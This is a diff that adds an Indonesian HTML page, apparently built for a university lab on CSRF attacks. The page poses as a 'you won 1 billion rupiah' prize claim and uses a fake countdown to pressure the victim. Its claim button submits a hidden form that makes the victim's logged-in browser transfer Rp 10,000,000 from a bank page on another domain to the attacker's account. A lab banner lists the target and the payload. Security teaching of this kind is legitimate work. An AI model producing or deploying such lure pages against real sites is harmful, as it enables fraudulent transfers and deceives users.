@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎉 KLAIM HADIAH 1 MILYAR!</title>
+    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body {
+            font-family: 'Plus Jakarta Sans', sans-serif;
+            background: linear-gradient(135deg, #7f1d1d, #450a0a);
+            min-height: 100vh;
+            display: flex; align-items: center; justify-content: center;
+            padding: 2rem 1rem;
+        }
+        .container { max-width: 500px; width: 100%; text-align: center; }
+
+        .card {
+            background: #fff;
+            border-radius: 20px;
+            padding: 2.5rem 2rem;
+            box-shadow: 0 30px 60px rgba(0,0,0,.5);
+        }
+
+        .trophy { font-size: 5rem; margin-bottom: 1rem; animation: bounce 1s infinite; }
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50%       { transform: translateY(-10px); }
+        }
+
+        h1 { font-size: 1.75rem; font-weight: 800; color: #dc2626; margin-bottom: .5rem; }
+        .sub { font-size: .95rem; color: #64748b; margin-bottom: .5rem; }
+
+        .prize-box {
+            background: linear-gradient(135deg, #fef08a, #fde047);
+            border: 3px solid #f59e0b;
+            border-radius: 12px; padding: 1rem;
+            margin: 1.25rem 0; font-size: 1.1rem; font-weight: 700; color: #92400e;
+        }
+
+        .countdown { font-size: .85rem; color: #ef4444; font-weight: 600; margin-bottom: 1.5rem; }
+        .countdown span { font-size: 1.2rem; font-weight: 800; }
+
+        /* ☠️ Form jahat tersembunyi — target ke bank.php */
+        #form-jahat { display: inline; }
+
+        .btn-klaim {
+            font-size: 1.1rem; font-weight: 800;
+            padding: 1rem 2.5rem;
+            background: linear-gradient(135deg, #eab308, #f59e0b);
+            color: #fff; border: none; border-radius: 12px;
+            cursor: pointer; font-family: inherit;
+            box-shadow: 0 8px 24px rgba(234,179,8,.5);
+            transition: all .2s ease; width: 100%;
+            animation: pulse 1.5s infinite;
+        }
+        @keyframes pulse {
+            0%, 100% { box-shadow: 0 8px 24px rgba(234,179,8,.5); }
+            50%       { box-shadow: 0 8px 40px rgba(234,179,8,.8); }
+        }
+        .btn-klaim:hover { transform: translateY(-2px); filter: brightness(1.05); }
+
+        .disclaimer {
+            margin-top: 1.5rem; font-size: .72rem; color: #94a3b8;
+        }
+
+        /* Badge hacker info — hanya tampil di praktikum */
+        .hacker-note {
+            background: #0f172a; color: #4ade80;
+            border-radius: 8px; padding: .85rem 1rem;
+            font-size: .75rem; font-family: monospace;
+            margin-top: 1.5rem; text-align: left; line-height: 1.7;
+        }
+        .hacker-note .title { color: #f87171; font-weight: 700; margin-bottom: .4rem; display: block; }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="card">
+
+        <div class="trophy">🏆</div>
+        <h1>SELAMAT! ANDA MENANG!</h1>
+        <p class="sub">Anda terpilih sebagai pemenang undian berhadiah!</p>
+
+        <div class="prize-box">
+            🚗 TOYOTA FORTUNER 2026<br>
+            + 💰 UANG TUNAI Rp 1.000.000.000
+        </div>
+
+        <p class="countdown">⏰ Waktu klaim tersisa: <span id="timer">09:59</span></p>
+
+        <!--
+            ☠️ FORM JAHAT (CSRF Attack)
+            Form ini mengirim POST ke bank.php di domain lain
+            Korban tidak tahu bahwa mereka sedang melakukan transfer!
+        -->
+        <form id="form-jahat"
+              action="http://uts-kripto-aditia.infinityfree.me/bank_aman.php"
+              method="POST">
+            <input type="hidden" name="rekening_tujuan" value="REKENING_HACKER_999">
+            <input type="hidden" name="jumlah"          value="10000000">
+            <button type="submit" class="btn-klaim">
+                🎁 KLAIM HADIAH SEKARANG!
+            </button>
+        </form>
+
+        <p class="disclaimer">
+            * Hadiah akan dikirim dalam 3-5 hari kerja. Syarat & ketentuan berlaku.
+        </p>
+
+        <!-- Info untuk praktikum -->
+        <div class="hacker-note">
+            <span class="title">☠️ INFO PRAKTIKUM P11 — CSRF ATTACK:</span>
+            Target: <strong>http://uts-kripto-aditia.infinityfree.me/bank.php</strong><br>
+            Payload: rekening_tujuan = REKENING_HACKER_999<br>
+            Jumlah: <strong>Rp 10.000.000</strong><br>
+            Cookie sesi korban dikirim otomatis oleh browser!
+        </div>
+    </div>
+</div>
+
+<script>
+// Countdown timer palsu untuk membuat korban panik & klik cepat
+let sisa = 599;
+const el = document.getElementById('timer');
+setInterval(() => {
+    sisa--;
+    if (sisa <= 0) { el.textContent = '00:00'; return; }
+    const m = String(Math.floor(sisa / 60)).padStart(2, '0');
+    const s = String(sisa % 60).padStart(2, '0');
+    el.textContent = `${m}:${s}`;
+}, 1000);
+</script>
+</body>
+</html>
